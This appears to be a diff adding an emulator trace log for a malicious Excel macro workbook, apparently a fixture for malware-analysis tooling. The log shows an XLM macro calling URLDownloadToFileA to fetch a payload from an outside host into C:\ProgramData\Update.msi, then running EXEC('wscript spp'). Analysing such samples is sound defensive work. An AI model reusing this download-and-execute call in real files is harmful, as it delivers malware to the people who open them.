@@ -1,0 +1,6 @@
+DOC:document                                     , Load              , opened Excel macro-enabled workbook (.xlsm); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Macro1!F13
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Macro1!F13
+XLM:F20                                          , HostAction        , CALL("Urlmon","URLDownloadToFileA","JJCCJJ",0,"https://ipmasheen.xyz/sjkdmncskdnjmc.php","C:\ProgramData\Update.msi",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://ipmasheen.xyz/sjkdmncskdnjmc.php","C:\ProgramData\Update.msi",0,0) -> 0 [PartialEvaluation]
+XLM:F24                                          , HostAction        , EXEC("wscript spp")
